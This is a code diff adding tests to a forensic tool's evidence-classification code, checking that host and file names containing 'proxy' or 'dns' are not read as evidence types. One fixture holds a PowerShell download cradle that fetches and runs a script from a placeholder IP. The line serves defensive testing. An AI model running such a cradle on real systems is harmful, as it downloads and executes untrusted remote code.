@@ -16,6 +16,8 @@ import {
   type ResolvedSubjectScope,
 } from "../../src/analysis/hypothesis.js";
 import type { ForensicEvent } from "../../src/analysis/stateTypes.js";
+import { parseNuclei } from "../../src/analysis/nucleiImport.js";
+import { parsePsTranscript } from "../../src/analysis/psTranscriptImport.js";
 
 function ev(id: string, sources: string[], artifactName?: string, asset?: string): ForensicEvent {
   return {
@@ -441,12 +443,7 @@ describe("gateRefutedSeeds — analyst attestation (#1111)", () => {
     const attested = new Map([
       ["execution", attestation({ confirmedBy: "b.reviewer@example.invalid" })] as const,
     ]);
-    const { seeds } = gateRefutedSeeds(
-      [seed("The payload never ran on the host")],
-      [],
-      undefined,
-      attested,
-    );
+    const { seeds } = gateRefutedSeeds([seed("The payload never ran on the host")], [], undefined, attested);
     expect(seeds[0].description).toContain("analyst-attested coverage");
     expect(seeds[0].description).toContain("b.reviewer@example.invalid");
     expect(seeds[0].description).toContain("execution");
@@ -478,5 +475,95 @@ describe("gateRefutedSeeds — analyst attestation (#1111)", () => {
   it("defaults to no attestations when the fourth argument is omitted (backward compatible)", () => {
     const { seeds } = gateRefutedSeeds([seed("The payload never ran on the host")], collection);
     expect(seeds[0].status).toBe("unknown");
+  });
+});
+
+// #4202: a computer name, a transcript's file name or a scan template's name can contain "proxy",
+// "dns" or "service". Those letters say nothing about which evidence the case holds.
+describe("names that are not an evidence type (#4202)", () => {
+  const SEP = "**********************";
+  // The rows the real importer makes of one download cradle typed on `host`.
+  const transcriptRows = (host: string, random = "AbCdEf12"): ForensicEvent[] => {
+    const text = [
+      SEP,
+      "Windows PowerShell transcript start",
+      "Start time: 20990102030405",
+      String.raw`Username: CONTOSO\alice`,
+      String.raw`RunAs User: CONTOSO\alice`,
+      `Machine: ${host} (Microsoft Windows NT 10.0.19045.0)`,
+      "Host Application: powershell.exe",
+      "Process ID: 4242",
+      SEP,
+      String.raw`PS C:\Users\alice> IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')`,
+    ].join("\n");
+    const { events } = parsePsTranscript(text, `PowerShell_transcript.${host}.${random}.20990102030405.txt`);
+    return events.map((e, i) => ({ ...ev(`${host}-${i}`, []), ...e, id: `${host}-${i}` }));
+  };
+  const classesOf = (...events: ForensicEvent[]) => [...collectedEvidenceClasses(events)].sort();
+  const collection = (name: string) => ev("c", ["Velociraptor"], `Custom.Collect.Companion.${name}`);
+
+  it.each([
+    ["PROXY01", "AbCdEf12", "Data was exfiltrated from the host"],
+    ["DNS01", "AbCdEf12", "Data was exfiltrated from the host"],
+    ["AUSNSW01", "AbCdEf12", "The archive was deleted"],
+    ["SYSMON01", "AbCdEf12", "The payload was detonated"],
+    ["CRONOS-SRV", "AbCdEf12", "A scheduled task was created"],
+    ["WS01", "aUsnEf12", "The archive was deleted"],
+  ])("a transcript from %s (%s) does not keep '%s' refuted", (host, random, claim) => {
+    const rows = transcriptRows(host, random);
+    expect(rows[0].artifactName).toContain(`${host}.${random}`);
+    expect(rows[0].asset).toBe(host);
+    expect(classesOf(...rows)).toEqual([]);
+    expect(gateRefutedSeeds([seed(claim)], rows).seeds[0].status).toBe("unknown");
+  });
+
+  it("does not keep a claim about the proxy computer refuted when other hosts are in the case", () => {
+    const rows = [...transcriptRows("PROXY01"), ...transcriptRows("WS02")];
+    const claim = seed("Data was exfiltrated", "refuted", { kind: "hosts", hosts: ["PROXY01"] });
+    expect(gateRefutedSeeds([claim], rows).seeds[0].status).toBe("unknown");
+  });
+
+  it("keeps the other source label of a merged row, and ignores the name it cannot attribute", () => {
+    const file = "PowerShell_transcript.PROXY01.AbCdEf12.20990102030405.txt";
+    expect(classesOf(ev("m", ["PowerShell transcript", "Sysmon"], file))).toEqual(["execution"]);
+    const merged = ev("m", ["PowerShell transcript", "Velociraptor"], "Windows.NTFS.MFT");
+    expect(classesOf(merged)).toEqual([]);
+    expect(classesOf(merged, ev("n", ["Velociraptor"], "Windows.NTFS.MFT"))).toEqual(["file-activity"]);
+  });
+
+  it.each([
+    ["Collect_Windows_EventLogs_Evtx_on_PROXY01/Pivot0", []],
+    [`Collect_Windows_EventLogs_Evtx_on_PROXY01.D${"0a".repeat(16)}/Pivot0`, []],
+    ["Collect_Windows_EventLogs_Evtx_on_dns01_example_c", []],
+    ["Collect_Windows_System_TaskScheduler_on_PROXY01/Pivot0", ["persistence"]],
+    ["Collect_Windows_NTFS_MFT_on_WS01/Pivot0", ["file-activity"]],
+    ["Collect_Windows_NTFS_MFT_on_DNS01_2099_01_02", ["file-activity"]],
+  ])("reads the artifact, not the computer, in the one-host collection %s", (name, expected) => {
+    expect(classesOf(collection(name))).toEqual(expected);
+  });
+
+  it.each(["apache-httpd-rce", "exposed-service-config"])(
+    "a Nuclei hit of template %s is not collected evidence",
+    (template) => {
+      const { events } = parseNuclei(
+        JSON.stringify({
+          "template-id": template,
+          info: { name: "Example finding", severity: "high" },
+          type: "http",
+          host: "www.example.com",
+          "matched-at": "https://www.example.com/",
+          timestamp: "2099-01-02T05:04:05Z",
+        }),
+      );
+      expect(events.map((e) => e.artifactName)).toEqual([template]);
+      expect(classesOf(...events.map((e) => ({ ...ev("n", []), ...e })))).toEqual([]);
+    },
+  );
+
+  it("does not take the Linux system journal for the NTFS change journal", () => {
+    expect(classesOf(ev("a", ["journald"]))).toEqual([]);
+    expect(classesOf(ev("b", ["Velociraptor"], "Linux.Forensics.Journal"))).toEqual([]);
+    expect(classesOf(ev("c", ["Velociraptor"], "Windows.Forensics.Usn"))).toEqual(["file-activity"]);
+    expect(classesOf(ev("d", ["UsnJrnl"]))).toEqual(["file-activity"]);
   });
 });
